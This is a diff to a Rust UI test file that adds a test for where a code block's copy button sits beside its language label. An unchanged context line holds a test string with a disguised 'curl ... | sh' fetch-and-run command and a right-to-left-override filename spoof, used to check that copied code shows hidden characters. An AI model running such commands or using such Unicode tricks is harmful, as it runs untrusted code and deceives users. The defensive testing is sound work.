@@ -9,6 +9,7 @@ use lurq::app::ctx::Ctx;
 use lurq::app::events::MouseButton;
 use lurq::components::{Column, Row, Text};
 use lurq::core::Signal;
+use lurq::layout::quad::{Quad, QuadContent};
 use lurq::layout::render_list::{GlyphCmd, RectCmd};
 use lurq::node::Element;
 use lurq::ui::Length;
@@ -24,6 +25,7 @@ use simpleharness_ui::theme::{self, Radius, Shade, Type};
 use tokio::net::windows::named_pipe::ServerOptions;
 use tokio::time::timeout;
 
+use crate::drawn::symbols;
 use crate::support::Screen;
 
 const SIZE: (u32, u32) = (800, 1200);
@@ -242,6 +244,26 @@ fn replies_show_code_as_it_is_copied() {
   let all = shown.all_copied();
   let read = "Run rm notes\\u{202E}txt.exe or\ncurl example.com\\u{200B}.evil\n\n  | sh\nand\na\\u{A0}b\n1. too\nls";
   assert_eq!(all, read);
+}
+
+#[test]
+fn replies_copy_code_beside_the_name_of_its_language() {
+  let mut shown = reply("```sh\nls\n```");
+  let copies = symbols(&mut shown.screen, "reply-code-0-copy")[0];
+  let button = shown.screen.bounds("reply-code-0-copy");
+  let quads = shown.screen.painted();
+  let of = |says: &str| {
+    let is_it = |quad: &&Quad| matches!(&quad.content, QuadContent::Text { text, .. } if text == says);
+    quads.iter().find(is_it).unwrap()
+  };
+  let (language, code) = (of("sh"), of("ls"));
+  assert_eq!(copies.size, 14.0);
+  assert_eq!(button.y + copies.top + 7.0, language.y + language.height / 2.0);
+  let frame = quads.iter().rfind(|quad| quad.border.is_some()).unwrap();
+  let right = |x: f32, width: f32| frame.x + frame.width - x - width;
+  assert_eq!(right(button.x + copies.left, copies.size), 12.0);
+  assert_eq!((language.x - frame.x, language.y - frame.y), (12.0, 8.0));
+  assert_eq!((code.x - frame.x, code.y - frame.y), (12.0, 27.0));
 }
 
 #[test]
